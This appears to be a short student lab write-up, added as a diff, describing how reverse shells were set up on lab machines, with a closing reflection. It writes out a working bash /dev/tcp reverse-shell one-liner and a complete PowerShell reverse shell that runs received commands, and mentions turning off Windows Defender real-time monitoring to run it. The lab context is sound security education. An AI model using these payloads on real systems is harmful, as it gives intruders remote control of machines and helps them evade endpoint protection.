@@ -1,0 +1,6 @@
+In this lab we used a reverse shell on pippin by creating a shell script with this one liner ```/bin/bash -i &> /dev/tcp/10.0.99.25/4449 0>&1
+``` and then using ```nc``` to listen on the port for a connection. Then we did the same thing on a windows machine, the only difference was we had to go into the settings and turn off windows defender real time monitoring to run a powershell command. ```powershell -c "$client = New-Object System.Net.Sockets.TCPClient('ATTACKERIP',ATTACKERPORT); $stream = $client.GetStream();[byte[]]$bytes = 0..65535|%{0}; while(($i = $stream.Read($bytes, 0, $bytes.length)) -ne 0){;$data= (New-Object -TypeName System.Text.ASCIIENcoding).GetString($bytes,0,$i);$sendback = (iex $data 2>&1 | Out-String);$sendback2 = $sendback + 'PS ' + (pwd).Path + '> ';$sendbyte = ([text.encoding]::ASCII).GetBytes($sendback2);$stream.Write($sendbyte,0,$sendbyte.Length);$stream.Flush()};$client.Close()"```
+Then finally I used a python one liner to get a reverse sehll on rocky. 
+
+# reflection
+I did not find anything on this lab particularly difficult, other than some login issues initially. 
